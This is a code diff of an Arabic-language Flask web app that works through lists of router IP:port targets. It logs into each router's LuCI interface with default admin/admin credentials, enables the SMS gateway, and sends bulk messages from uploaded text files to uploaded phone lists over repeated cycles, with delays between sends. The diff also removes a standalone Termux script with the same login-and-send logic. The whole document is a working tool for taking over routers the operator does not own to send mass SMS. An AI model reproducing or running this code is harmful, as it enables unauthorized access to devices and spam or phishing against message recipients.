@@ -1,9 +1,13 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Sender (Multi-Slot)
+As3ad Platform - Router SMS Sender (Multi-Slot, Sequential)
 منصة إرسال SMS عبر راوترات TR1905 / LuCI - تبويبين مستقلين
-النصوص تُقرأ فقط من ملفات يرفعها المستخدم (texts_1.txt / texts_2.txt)
+- ملف عناوين (راوترات): targets_<slot>.txt
+- ملف أرقام (هواتف): phones_<slot>.txt
+- ملف نصوص: texts_<slot>.txt
+- دورات متعددة (تكرار المرور على كل الراوترات)
+- تأخير بين راوتر وراوتر (معالجة تسلسلية لتخفيف الضغط)
 """
 
 import os
@@ -13,7 +17,6 @@ import random
 import threading
 from datetime import datetime
 from functools import wraps
-from concurrent.futures import ThreadPoolExecutor, as_completed
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
 
 try:
@@ -26,18 +29,17 @@ except ImportError:
 app = Flask(__name__)
 app.secret_key = "As3ad_Enterprise_Secret_2024"
 
-# ====================== إعدادات ======================
 DEFAULT_SMS_USER = "smsuser"
 DEFAULT_SMS_PASS = "123456"
 DEFAULT_ROUTER_USER = "admin"
 DEFAULT_ROUTER_PASS = "admin"
 
-# ====================== إدارة التبويبات (Slots) ======================
 SLOT_IDS = [1, 2]
 
 def slot_files(slot):
     return {
         "targets":  f"targets_{slot}.txt",
+        "phones":   f"phones_{slot}.txt",
         "texts":    f"texts_{slot}.txt",
         "checked":  f"sms_checked_{slot}.txt",
         "success":  f"sms_success_{slot}.txt",
@@ -49,10 +51,11 @@ def new_job_state():
     return {
         "running": False, "stop_requested": False,
         "total": 0, "done": 0, "success": 0, "failed": 0,
-        "current_target": "", "started_at": None,
-        "messages_per_ip": 1, "workers": 4,
+        "current_target": "", "current_cycle": 0, "started_at": None,
+        "messages_per_ip": 1, "cycles": 1,
         "delay_min": 8, "delay_max": 18,
-        "phone": "",
+        "delay_between_routers": 30,
+        "phones_count": 0, "texts_count": 0,
     }
 
 current_jobs = {s: new_job_state() for s in SLOT_IDS}
@@ -60,6 +63,10 @@ job_locks = {s: threading.Lock() for s in SLOT_IDS}
 
 def valid_slot(slot):
     return slot in SLOT_IDS
+
+def save_job(slot):
+    with job_locks[slot]:
+        save_json(slot_files(slot)["job"], dict(current_jobs[slot]))
 
 # ====================== دوال مساعدة ======================
 def load_json(path, default=None):
@@ -191,98 +198,135 @@ def send_sms(session, protocol, host, port, phone, text):
     except Exception as e:
         return False, str(e)[:120]
 
-def process_one_target(target, phone, messages_per_ip, delay_min, delay_max, texts_list, stop_event):
+def process_router_cycle(target, messages_per_ip, phone_getter, texts_list,
+                          delay_min, delay_max, stop_event):
+    """معالجة راوتر واحد لدورة واحدة: يرسل messages_per_ip رسالة"""
     full = normalize_target(target)
     if not full:
-        return full, False, "INVALID TARGET"
+        return False, "INVALID TARGET"
     host, port = full.split(":")
     session = requests.Session()
     session.verify = False
 
     protocol, stok = router_login(session, host, port)
     if not stok:
-        return full, False, "LOGIN FAIL"
+        return False, "LOGIN FAIL"
     if not enable_sms_gateway(session, protocol, host, port, stok):
         time.sleep(1)
         if not enable_sms_gateway(session, protocol, host, port, stok):
-            return full, False, "GATEWAY FAIL"
+            return False, "GATEWAY FAIL"
     time.sleep(1.5)
+
     success_count = 0
     for i in range(messages_per_ip):
         if stop_event.is_set():
             break
-        text = random.choice(texts_list) if texts_list else f"Msg-{i+1}"
-        ok, resp = send_sms(session, protocol, host, port, phone, text)
+        phone = phone_getter()
+        text = random.choice(texts_list)
+        ok, _ = send_sms(session, protocol, host, port, phone, text)
         if ok:
             success_count += 1
-        time.sleep(random.uniform(delay_min, delay_max))
+        delay = random.uniform(delay_min, delay_max)
+        if stop_event.wait(delay):
+            break
+
     if success_count > 0:
-        return full, True, f"SENT {success_count}/{messages_per_ip}"
-    return full, False, "SMS FAIL"
+        return True, f"SENT {success_count}/{messages_per_ip}"
+    return False, "SMS FAIL"
 
-# ====================== تشغيل المهمة (لكل Slot) ======================
-def run_job(slot, phone, messages_per_ip, workers, delay_min, delay_max):
+# ====================== تشغيل المهمة ======================
+def run_job(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers):
     files = slot_files(slot)
-    job = current_jobs[slot]
-
     stop_event = threading.Event()
-    with job_locks[slot]:
-        job.update({
-            "stop_requested": False, "running": True,
-            "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-            "phone": phone, "messages_per_ip": messages_per_ip,
-            "workers": workers, "delay_min": delay_min, "delay_max": delay_max,
-            "done": 0, "success": 0, "failed": 0,
-        })
 
+    phones = load_lines(files["phones"])
+    texts = load_lines(files["texts"])
     all_targets = load_lines(files["targets"])
     already = load_checked(slot)
     remaining = [t for t in all_targets if normalize_target(t) not in already]
-    job["total"] = len(remaining)
-    save_json(files["job"], job)
 
-    if not remaining:
-        job["running"] = False
-        save_json(files["job"], job)
+    with job_locks[slot]:
+        current_jobs[slot].update({
+            "stop_requested": False, "running": True,
+            "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            "messages_per_ip": messages_per_ip, "cycles": cycles,
+            "delay_min": delay_min, "delay_max": delay_max,
+            "delay_between_routers": delay_between_routers,
+            "phones_count": len(phones), "texts_count": len(texts),
+            "done": 0, "success": 0, "failed": 0, "current_cycle": 0,
+            "current_target": "",
+            "total": len(remaining) * cycles,
+        })
+    save_job(slot)
+
+    if not remaining or not phones or not texts:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+        save_job(slot)
         return
 
-    # النصوص: من الملف فقط (مضمون من /api/start)
-    texts_list = load_lines(files["texts"])
+    phone_idx = 0
+    def next_phone():
+        nonlocal phone_idx
+        p = phones[phone_idx % len(phones)]
+        phone_idx += 1
+        return p
 
-    def worker_wrapper(target):
-        if job.get("stop_requested"):
-            stop_event.set()
-            return None
-        job["current_target"] = target
-        return process_one_target(
-            target, phone, messages_per_ip, delay_min, delay_max, texts_list, stop_event
-        )
+    routers_success = set()
+    job = current_jobs[slot]
 
     try:
-        with ThreadPoolExecutor(max_workers=workers) as executor:
-            futures = {executor.submit(worker_wrapper, t): t for t in remaining}
-            for future in as_completed(futures):
+        for cycle in range(cycles):
+            if job.get("stop_requested"):
+                stop_event.set()
+                break
+            with job_locks[slot]:
+                job["current_cycle"] = cycle + 1
+            save_job(slot)
+
+            for idx, target in enumerate(remaining):
                 if job.get("stop_requested"):
                     stop_event.set()
                     break
-                result = future.result()
-                if result is None:
-                    continue
-                target, ok, msg = result
-                append_line(files["checked"], target)
-                job["done"] += 1
+
+                with job_locks[slot]:
+                    job["current_target"] = target
+                save_job(slot)
+
+                ok, msg = process_router_cycle(
+                    target, messages_per_ip, next_phone, texts,
+                    delay_min, delay_max, stop_event
+                )
+
+                with job_locks[slot]:
+                    job["done"] += 1
+                    if ok:
+                        job["success"] += 1
+                        routers_success.add(normalize_target(target))
+                    else:
+                        job["failed"] += 1
+                save_job(slot)
+
                 if ok:
-                    job["success"] += 1
-                    append_line(files["success"], f"{target} | {msg}")
-                else:
-                    job["failed"] += 1
-                save_json(files["job"], job)
+                    append_line(files["success"], f"{target} | cycle {cycle+1} | {msg}")
+
+                # تأخير بين راوتر وراوتر (لا نطبّقه بعد آخر راوتر بآخر دورة)
+                is_last = (cycle == cycles - 1 and idx == len(remaining) - 1)
+                if not is_last and not job.get("stop_requested"):
+                    if stop_event.wait(delay_between_routers):
+                        break
+
+        # تعليم الراوترات اللي نجحت مرة على الأقل بأنها منتهية
+        for t in routers_success:
+            append_line(files["checked"], t)
     except Exception as e:
-        job["current_target"] = f"ERROR: {e}"
+        with job_locks[slot]:
+            job["current_target"] = f"ERROR: {e}"
     finally:
-        job["running"] = False
-        job["current_target"] = ""
-        save_json(files["job"], job)
+        with job_locks[slot]:
+            job["running"] = False
+            job["current_target"] = ""
+        save_job(slot)
 
 # ====================== حماية ======================
 def require_login(f):
@@ -335,7 +379,7 @@ button:hover{opacity:.9;transform:translateY(-1px)}
 </html>
 """
 
-# ====================== HTML: Dashboard مع تبويبات ======================
+# ====================== HTML: Dashboard ======================
 DASHBOARD_HTML = """
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
@@ -362,6 +406,7 @@ input,select,textarea{width:100%;padding:12px;background:rgba(0,0,0,.3);border:1
 input:focus,select:focus,textarea:focus{border-color:var(--primary)}
 textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-family:monospace}
 .row{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+.row3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:14px}
 .btn{padding:13px 18px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:14px;display:inline-flex;align-items:center;gap:8px;transition:.2s}
 .btn-p{background:var(--primary);color:#000}
 .btn-s{background:var(--success);color:#fff}
@@ -384,7 +429,8 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .tab.active .badge{background:rgba(0,240,255,.15);color:var(--primary)}
 .req{color:var(--danger);font-size:12px;font-weight:700}
 .hint{font-size:12px;color:var(--muted);margin-top:6px}
-@media(max-width:700px){.row{grid-template-columns:1fr 1fr}.stat{grid-template-columns:1fr 1fr}}
+.split{display:grid;grid-template-columns:1fr 1fr;gap:18px}
+@media(max-width:700px){.row,.row3,.split{grid-template-columns:1fr}.stat{grid-template-columns:1fr 1fr}}
 </style>
 </head>
 <body>
@@ -410,8 +456,9 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
   <div class="progress-bar"><div id="prog" style="width:0%"></div></div>
   <div class="info" id="statusLine">الحالة: جاهز</div>
 
+  <!-- العناوين -->
   <div class="card">
-    <div class="card-title">1) ملف العناوين (IP:Port)</div>
+    <div class="card-title">1) ملف العناوين (IP:Port) <span class="req">(إلزامي)</span></div>
     <div class="fg">
       <label>ارفع ملف .txt (كل سطر ip:port)</label>
       <input type="file" id="targetsFile" accept=".txt">
@@ -424,51 +471,68 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     <span id="targetsInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
   </div>
 
-  <div class="card">
-    <div class="card-title">2) نصوص الرسائل <span class="req">(إلزامي)</span></div>
-    <div class="fg">
-      <label>ارفع ملف .txt — كل سطر = رسالة</label>
-      <input type="file" id="textsFile" accept=".txt">
+  <!-- الأرقام + النصوص -->
+  <div class="split">
+    <div class="card">
+      <div class="card-title">2) ملف الأرقام <span class="req">(إلزامي)</span></div>
+      <div class="fg">
+        <label>ارفع ملف .txt — كل سطر = رقم</label>
+        <input type="file" id="phonesFile" accept=".txt">
+      </div>
+      <button class="btn btn-p" onclick="savePhones()">💾 حفظ الأرقام</button>
+      <span id="phonesInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
+      <p class="hint">يتم توزيع الأرقام بالتناوب على الرسائل.</p>
     </div>
-    <button class="btn btn-p" onclick="saveTexts()">💾 حفظ النصوص</button>
-    <span id="textsInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
-    <p class="hint">لا يمكن بدء التشغيل قبل رفع ملف نصوص لهذا التبويب.</p>
+
+    <div class="card">
+      <div class="card-title">3) ملف النصوص <span class="req">(إلزامي)</span></div>
+      <div class="fg">
+        <label>ارفع ملف .txt — كل سطر = رسالة</label>
+        <input type="file" id="textsFile" accept=".txt">
+      </div>
+      <button class="btn btn-p" onclick="saveTexts()">💾 حفظ النصوص</button>
+      <span id="textsInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
+      <p class="hint">اختيار عشوائي من الملف لكل رسالة.</p>
+    </div>
   </div>
 
+  <!-- الإعدادات -->
   <div class="card">
-    <div class="card-title">3) إعدادات الإرسال</div>
-    <div class="row">
+    <div class="card-title">4) إعدادات الإرسال</div>
+    <div class="row3">
       <div class="fg">
-        <label>رقم الهاتف المستلم (دولي)</label>
-        <input type="text" id="phone" placeholder="+9725xxxxxxxx" dir="ltr" style="text-align:left">
-      </div>
-      <div class="fg">
-        <label>عدد الرسائل لكل IP</label>
+        <label>عدد الرسائل لكل راوتر (بالدورة)</label>
         <input type="number" id="msgPerIp" value="1" min="1" max="20">
       </div>
+      <div class="fg">
+        <label>عدد الدورات (لكل الراوترات)</label>
+        <input type="number" id="cycles" value="1" min="1" max="50">
+      </div>
+      <div class="fg">
+        <label>تأخير بين الراوترات (ثانية)</label>
+        <input type="number" id="delayBetweenRouters" value="30" min="0" max="3600">
+      </div>
     </div>
     <div class="row">
       <div class="fg">
-        <label>عدد الثريدات (1-8)</label>
-        <input type="number" id="workers" value="4" min="1" max="8">
+        <label>تأخير بين الرسائل (ثانية) — من</label>
+        <input type="number" id="delayMin" value="8" min="3" max="60">
       </div>
       <div class="fg">
-        <label>تأخير بين الرسائل (ثانية)</label>
-        <div style="display:flex;gap:8px">
-          <input type="number" id="delayMin" value="8" min="3" max="60" placeholder="من">
-          <input type="number" id="delayMax" value="18" min="5" max="90" placeholder="إلى">
-        </div>
+        <label>تأخير بين الرسائل (ثانية) — إلى</label>
+        <input type="number" id="delayMax" value="18" min="5" max="90">
       </div>
     </div>
+    <p class="hint">🔹 المعالجة تسلسلية (راوتر واحد في كل مرة) لتفادي الضغط.</p>
   </div>
 
+  <!-- التحكم -->
   <div class="card">
-    <div class="card-title">4) التحكم</div>
+    <div class="card-title">5) التحكم</div>
     <div class="btns">
       <button class="btn btn-s" id="btnStart" onclick="startJob()">▶ تشغيل / استئناف</button>
       <button class="btn btn-d" id="btnStop" onclick="stopJob()" disabled>⏹ إيقاف</button>
       <button class="btn btn-w" onclick="resetProgress()">↺ تصفير التقدم</button>
-      <button class="btn btn-p" onclick="downloadTermux()">⬇ تنزيل سكربت Termux</button>
       <button class="btn btn-p" onclick="downloadSuccess()">⬇ تحميل النتائج الناجحة</button>
     </div>
   </div>
@@ -478,29 +542,27 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 let activeSlot = 1;
 const slotStatus = {1: null, 2: null};
 const forms = {
-  1: {phone:'', msgPerIp:1, workers:4, delayMin:8, delayMax:18},
-  2: {phone:'', msgPerIp:1, workers:4, delayMin:8, delayMax:18}
+  1: {msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18},
+  2: {msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18}
 };
 
-/* ---------- Form state ---------- */
 function readForm() {
   return {
-    phone: document.getElementById('phone').value,
     msgPerIp: document.getElementById('msgPerIp').value,
-    workers: document.getElementById('workers').value,
+    cycles: document.getElementById('cycles').value,
+    delayBetweenRouters: document.getElementById('delayBetweenRouters').value,
     delayMin: document.getElementById('delayMin').value,
     delayMax: document.getElementById('delayMax').value
   };
 }
 function writeForm(s) {
-  document.getElementById('phone').value = s.phone || '';
   document.getElementById('msgPerIp').value = s.msgPerIp || 1;
-  document.getElementById('workers').value = s.workers || 4;
+  document.getElementById('cycles').value = s.cycles || 1;
+  document.getElementById('delayBetweenRouters').value = s.delayBetweenRouters || 30;
   document.getElementById('delayMin').value = s.delayMin || 8;
   document.getElementById('delayMax').value = s.delayMax || 18;
 }
 
-/* ---------- Tabs ---------- */
 function switchTab(slot) {
   if (slot === activeSlot) return;
   forms[activeSlot] = readForm();
@@ -508,15 +570,12 @@ function switchTab(slot) {
   document.querySelectorAll('.tab').forEach(t => t.classList.toggle('active', +t.dataset.slot === slot));
   document.getElementById('activeSlotLabel').innerText = slot;
   writeForm(forms[slot]);
+  ['targetsPaste','targetsInfo','phonesInfo','textsInfo'].forEach(id => document.getElementById(id).innerText !== undefined ? document.getElementById(id).innerText = '' : document.getElementById(id).value = '');
   document.getElementById('targetsPaste').value = '';
-  document.getElementById('targetsInfo').innerText = '';
-  document.getElementById('textsInfo').innerText = '';
-  document.getElementById('targetsFile').value = '';
-  document.getElementById('textsFile').value = '';
+  ['targetsFile','phonesFile','textsFile'].forEach(id => document.getElementById(id).value = '');
   renderActiveStats();
 }
 
-/* ---------- Actions ---------- */
 async function saveTargets() {
   const file = document.getElementById('targetsFile').files[0];
   const paste = document.getElementById('targetsPaste').value;
@@ -529,9 +588,20 @@ async function saveTargets() {
   refreshBoth();
 }
 
+async function savePhones() {
+  const file = document.getElementById('phonesFile').files[0];
+  if (!file) { alert('اختر ملف أرقام'); return; }
+  const fd = new FormData();
+  fd.append('file', file);
+  const r = await fetch(`/api/save-phones/${activeSlot}`, {method:'POST', body:fd});
+  const d = await r.json();
+  document.getElementById('phonesInfo').innerText = d.message || d.error || '';
+  refreshBoth();
+}
+
 async function saveTexts() {
   const file = document.getElementById('textsFile').files[0];
-  if (!file) { alert('اختر ملف نصوص أولاً'); return; }
+  if (!file) { alert('اختر ملف نصوص'); return; }
   const fd = new FormData();
   fd.append('file', file);
   const r = await fetch(`/api/save-texts/${activeSlot}`, {method:'POST', body:fd});
@@ -541,12 +611,10 @@ async function saveTexts() {
 }
 
 async function startJob() {
-  const phone = document.getElementById('phone').value.trim();
-  if (!phone) { alert('أدخل رقم الهاتف'); return; }
   const body = {
-    phone,
     messages_per_ip: parseInt(document.getElementById('msgPerIp').value) || 1,
-    workers: parseInt(document.getElementById('workers').value) || 4,
+    cycles: parseInt(document.getElementById('cycles').value) || 1,
+    delay_between_routers: parseInt(document.getElementById('delayBetweenRouters').value) || 30,
     delay_min: parseInt(document.getElementById('delayMin').value) || 8,
     delay_max: parseInt(document.getElementById('delayMax').value) || 18
   };
@@ -572,10 +640,8 @@ async function resetProgress() {
   refreshBoth();
 }
 
-function downloadTermux()   { window.location.href = `/api/termux-script/${activeSlot}`; }
 function downloadSuccess() { window.location.href = `/api/download-success/${activeSlot}`; }
 
-/* ---------- Status ---------- */
 function updateTabs() {
   for (const s of [1, 2]) {
     const d = slotStatus[s];
@@ -601,9 +667,11 @@ function renderActiveStats() {
   const pct = d.total ? Math.round((d.done / d.total) * 100) : 0;
   document.getElementById('prog').style.width = pct + '%';
   let line = d.running ? '🟡 يعمل الآن' : '⚪ متوقف';
+  if (d.current_cycle > 0 && d.cycles > 0) line += ` | دورة: ${d.current_cycle}/${d.cycles}`;
   if (d.current_target) line += ' | ' + d.current_target;
   if (d.started_at) line += ' | بدأ: ' + d.started_at;
   if (d.targets_count !== undefined) line += ' | عناوين: ' + d.targets_count;
+  if (d.phones_count !== undefined) line += ' | أرقام: ' + d.phones_count;
   if (d.texts_count !== undefined) line += ' | نصوص: ' + d.texts_count;
   document.getElementById('statusLine').innerText = line;
   document.getElementById('btnStart').disabled = !!d.running;
@@ -635,7 +703,6 @@ function startPolling() {
   }, 3000);
 }
 
-/* ---------- Init ---------- */
 async function initSettings() {
   try {
     const r = await fetch('/api/settings');
@@ -643,9 +710,9 @@ async function initSettings() {
     for (const s of [1, 2]) {
       const sd = d[s] || {};
       forms[s] = {
-        phone: sd.phone || '',
         msgPerIp: sd.messages_per_ip || 1,
-        workers: sd.workers || 4,
+        cycles: sd.cycles || 1,
+        delayBetweenRouters: sd.delay_between_routers || 30,
         delayMin: sd.delay_min || 8,
         delayMax: sd.delay_max || 18
       };
@@ -687,7 +754,6 @@ def logout():
     session.pop("logged_in", None)
     return redirect(url_for("login"))
 
-# ---------- الأهداف ----------
 @app.route("/api/save-targets/<int:slot>", methods=["POST"])
 @require_login
 def api_save_targets(slot):
@@ -711,6 +777,22 @@ def api_save_targets(slot):
         fh.write("\n".join(cleaned) + "\n")
     return jsonify({"message": f"تم حفظ {len(cleaned)} عنوان", "count": len(cleaned)})
 
+@app.route("/api/save-phones/<int:slot>", methods=["POST"])
+@require_login
+def api_save_phones(slot):
+    if not valid_slot(slot):
+        return jsonify({"error": "invalid slot"}), 400
+    f = request.files.get("file")
+    if not f:
+        return jsonify({"message": "لا يوجد ملف"}), 400
+    content = f.read().decode("utf-8", errors="ignore")
+    lines = [l.strip() for l in content.splitlines() if l.strip() and not l.strip().startswith("#")]
+    if not lines:
+        return jsonify({"message": "الملف فارغ"}), 400
+    with open(slot_files(slot)["phones"], "w", encoding="utf-8") as fh:
+        fh.write("\n".join(lines) + "\n")
+    return jsonify({"message": f"تم حفظ {len(lines)} رقم"})
+
 @app.route("/api/save-texts/<int:slot>", methods=["POST"])
 @require_login
 def api_save_texts(slot):
@@ -727,7 +809,6 @@ def api_save_texts(slot):
         fh.write("\n".join(lines) + "\n")
     return jsonify({"message": f"تم حفظ {len(lines)} نص"})
 
-# ---------- Start/Stop/Reset ----------
 @app.route("/api/start/<int:slot>", methods=["POST"])
 @require_login
 def api_start(slot):
@@ -737,47 +818,52 @@ def api_start(slot):
     if job.get("running"):
         return jsonify({"error": "هذا التبويب يعمل بالفعل"}), 400
     data = request.json or {}
-    phone = (data.get("phone") or "").strip()
-    if not phone:
-        return jsonify({"error": "رقم الهاتف مطلوب"}), 400
 
     files = slot_files(slot)
     targets = load_lines(files["targets"])
     if not targets:
-        return jsonify({"error": "لا يوجد عناوين في هذا التبويب. احفظها أولاً"}), 400
-
+        return jsonify({"error": "لا يوجد عناوين في هذا التبويب"}), 400
+    phones = load_lines(files["phones"])
+    if not phones:
+        return jsonify({"error": "لا يوجد ملف أرقام. ارفع ملف أرقام أولاً"}), 400
     texts = load_lines(files["texts"])
     if not texts:
-        return jsonify({"error": "لا يوجد ملف نصوص لهذا التبويب. ارفع ملف نصوص أولاً"}), 400
+        return jsonify({"error": "لا يوجد ملف نصوص. ارفع ملف نصوص أولاً"}), 400
 
     messages_per_ip = max(1, min(20, int(data.get("messages_per_ip", 1))))
-    workers = max(1, min(8, int(data.get("workers", 4))))
+    cycles = max(1, min(50, int(data.get("cycles", 1))))
     delay_min = max(3, int(data.get("delay_min", 8)))
     delay_max = max(delay_min + 1, int(data.get("delay_max", 18)))
+    delay_between_routers = max(0, min(3600, int(data.get("delay_between_routers", 30))))
 
     save_json(files["settings"], {
-        "phone": phone,
         "messages_per_ip": messages_per_ip,
-        "workers": workers,
+        "cycles": cycles,
         "delay_min": delay_min,
         "delay_max": delay_max,
+        "delay_between_routers": delay_between_routers,
     })
 
     t = threading.Thread(
         target=run_job,
-        args=(slot, phone, messages_per_ip, workers, delay_min, delay_max),
+        args=(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers),
         daemon=True
     )
     t.start()
-    return jsonify({"status": "started", "slot": slot, "texts": len(texts)})
+    return jsonify({
+        "status": "started", "slot": slot,
+        "targets": len(targets), "phones": len(phones),
+        "texts": len(texts), "cycles": cycles,
+    })
 
 @app.route("/api/stop/<int:slot>", methods=["POST"])
 @require_login
 def api_stop(slot):
     if not valid_slot(slot):
         return jsonify({"error": "invalid slot"}), 400
-    current_jobs[slot]["stop_requested"] = True
-    save_json(slot_files(slot)["job"], current_jobs[slot])
+    with job_locks[slot]:
+        current_jobs[slot]["stop_requested"] = True
+    save_job(slot)
     return jsonify({"status": "stopping"})
 
 @app.route("/api/reset/<int:slot>", methods=["POST"])
@@ -791,31 +877,41 @@ def api_reset(slot):
     for k in ("checked", "success", "job"):
         if os.path.exists(files[k]):
             os.remove(files[k])
-    current_jobs[slot] = new_job_state()
+    with job_locks[slot]:
+        current_jobs[slot].update(new_job_state())
     return jsonify({"status": "reset"})
 
-# ---------- Status ----------
 @app.route("/api/status/<int:slot>")
 @require_login
 def api_status(slot):
     if not valid_slot(slot):
         return jsonify({"error": "invalid slot"}), 400
     files = slot_files(slot)
-    job = current_jobs[slot]
+    with job_locks[slot]:
+        job_snapshot = dict(current_jobs[slot])
     disk = load_json(files["job"], {})
-    status = {**job, **{k: disk.get(k, job.get(k)) for k in job}}
+
+    if job_snapshot.get("running"):
+        status = job_snapshot
+    else:
+        status = disk if disk else job_snapshot
+
     status["success"] = load_success_count(slot)
     already = load_checked(slot)
     all_t = load_lines(files["targets"])
     remaining = [t for t in all_t if normalize_target(t) not in already]
     status["targets_count"] = len(all_t)
+    status["phones_count"] = len(load_lines(files["phones"]))
     status["texts_count"] = len(load_lines(files["texts"]))
+    status["remaining_count"] = len(remaining)
+    status["checked_count"] = len(already)
     if not status.get("running"):
-        status["total"] = len(remaining)
-        status["done"] = len(already)
+        status["total"] = len(remaining) * status.get("cycles", 1)
+        status["done"] = 0
+        status["success"] = load_success_count(slot)
+        status["failed"] = 0
     return jsonify(status)
 
-# ---------- Settings ----------
 @app.route("/api/settings")
 @require_login
 def api_settings():
@@ -824,7 +920,6 @@ def api_settings():
         "2": load_json(slot_files(2)["settings"], {}),
     })
 
-# ---------- Downloads ----------
 @app.route("/api/download-success/<int:slot>")
 @require_login
 def api_download_success(slot):
@@ -838,174 +933,6 @@ def api_download_success(slot):
     return Response(
         content, mimetype="text/plain",
         headers={"Content-Disposition": f"attachment;filename=sms_success_{slot}.txt"}
-    )
-
-@app.route("/api/termux-script/<int:slot>")
-@require_login
-def api_termux_script(slot):
-    if not valid_slot(slot):
-        return "invalid slot", 400
-    job = current_jobs[slot]
-    st = load_json(slot_files(slot)["settings"], {})
-    phone = job.get("phone") or st.get("phone") or "+972500000000"
-    msg_per = job.get("messages_per_ip") or st.get("messages_per_ip", 1)
-    workers = job.get("workers") or st.get("workers", 4)
-    dmin = job.get("delay_min") or st.get("delay_min", 8)
-    dmax = job.get("delay_max") or st.get("delay_max", 18)
-
-    script = f'''#!/usr/bin/env python3
-# -*- coding: utf-8 -*-
-# As3ad SMS Sender - Termux Version (Slot {slot})
-# يحتاج ملفين: targets.txt و texts.txt في نفس المجلد
-
-import os, sys, time, random
-from concurrent.futures import ThreadPoolExecutor, as_completed
-
-try:
-    import requests, urllib3
-    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-except ImportError:
-    print("pip install requests urllib3")
-    sys.exit(1)
-
-PHONE = "{phone}"
-MSG_PER_IP = {msg_per}
-WORKERS = {workers}
-DELAY_MIN = {dmin}
-DELAY_MAX = {dmax}
-ROUTER_USER = "admin"
-ROUTER_PASS = "admin"
-SMS_USER = "smsuser"
-SMS_PASS = "123456"
-TARGETS_FILE = "targets.txt"
-TEXTS_FILE = "texts.txt"
-CHECKED_FILE = "sms_checked.txt"
-SUCCESS_FILE = "sms_success.txt"
-
-def normalize(t):
-    t = t.strip()
-    if not t: return None
-    if ":" in t:
-        h,p = t.rsplit(":",1)
-        return f"{{h.strip()}}:{{p.strip()}}"
-    return f"{{t.strip()}}:443"
-
-def load_lines(path):
-    if not os.path.exists(path): return []
-    with open(path,"r",encoding="utf-8",errors="ignore") as f:
-        return [l.strip() for l in f if l.strip() and not l.startswith("#")]
-
-def append(path, line):
-    with open(path,"a",encoding="utf-8") as f:
-        f.write(line+"\\n"); f.flush()
-        try: os.fsync(f.fileno())
-        except: pass
-
-def load_checked():
-    s=set()
-    for l in load_lines(CHECKED_FILE):
-        k=l.split("|")[0].strip()
-        n=normalize(k)
-        if n: s.add(n)
-    return s
-
-def login(session, host, port):
-    for proto in ("https","http"):
-        try:
-            base=f"{{proto}}://{{host}}:{{port}}"
-            url=f"{{base}}/cgi-bin/luci"
-            r=session.post(url, data={{"luci_username":ROUTER_USER,"luci_password":ROUTER_PASS}},
-                headers={{"Content-Type":"application/x-www-form-urlencoded","Origin":base,"Referer":url}},
-                timeout=12, allow_redirects=False, verify=False)
-            if r.status_code in (301,302):
-                loc=r.headers.get("Location","")
-                if "stok=" in loc:
-                    return proto, loc.split("stok=")[1].split("/")[0].split(";")[0]
-            if r.status_code==200 and "stok=" in r.url:
-                return proto, r.url.split("stok=")[1].split("/")[0]
-        except: continue
-    return None, None
-
-def enable_gw(session, proto, host, port, stok):
-    base=f"{{proto}}://{{host}}:{{port}}"
-    url=f"{{base}}/cgi-bin/luci/;stok={{stok}}/admin/services/sms/smsgateway"
-    try: session.get(url+"/", timeout=8, verify=False)
-    except: pass
-    try:
-        files={{"cbi.submit":(None,"1"),"cbi.cbe.sms.gateway.enabled":(None,"1"),
-               "cbid.sms.gateway.enabled":(None,"1"),"cbid.sms.gateway.username":(None,SMS_USER),
-               "cbid.sms.gateway.password":(None,SMS_PASS),"cbi.apply":(None,"Save & Apply")}}
-        r=session.post(url, files=files, timeout=15, verify=False)
-        if r.status_code==200: return True
-    except: pass
-    try:
-        data={{"cbi.submit":"1","cbi.cbe.sms.gateway.enabled":"1","cbid.sms.gateway.enabled":"1",
-              "cbid.sms.gateway.username":SMS_USER,"cbid.sms.gateway.password":SMS_PASS,"cbi.apply":"Save & Apply"}}
-        r=session.post(url, data=data, headers={{"Content-Type":"application/x-www-form-urlencoded"}}, timeout=15, verify=False)
-        if r.status_code==200: return True
-    except: pass
-    return False
-
-def send_sms(session, proto, host, port, text):
-    url=f"{{proto}}://{{host}}:{{port}}/cgi-bin/sms_send"
-    try:
-        r=session.get(url, params={{"username":SMS_USER,"password":SMS_PASS,"number":PHONE,"text":text}}, timeout=12, verify=False)
-        return r.status_code==200
-    except: return False
-
-def process(target, texts):
-    full=normalize(target)
-    if not full: return full, False, "INVALID"
-    host,port=full.split(":")
-    s=requests.Session(); s.verify=False
-    proto,stok=login(s,host,port)
-    if not stok: return full, False, "LOGIN FAIL"
-    if not enable_gw(s,proto,host,port,stok):
-        time.sleep(1)
-        if not enable_gw(s,proto,host,port,stok):
-            return full, False, "GATEWAY FAIL"
-    time.sleep(1.2)
-    ok_c=0
-    for i in range(MSG_PER_IP):
-        text=random.choice(texts)
-        if send_sms(s,proto,host,port,text): ok_c+=1
-        time.sleep(random.uniform(DELAY_MIN, DELAY_MAX))
-    if ok_c>0: return full, True, f"SENT {{ok_c}}/{{MSG_PER_IP}}"
-    return full, False, "SMS FAIL"
-
-def main():
-    if not os.path.exists(TARGETS_FILE):
-        print("حط ملف targets.txt فيه العناوين (سطر لكل ip:port)"); return
-    if not os.path.exists(TEXTS_FILE):
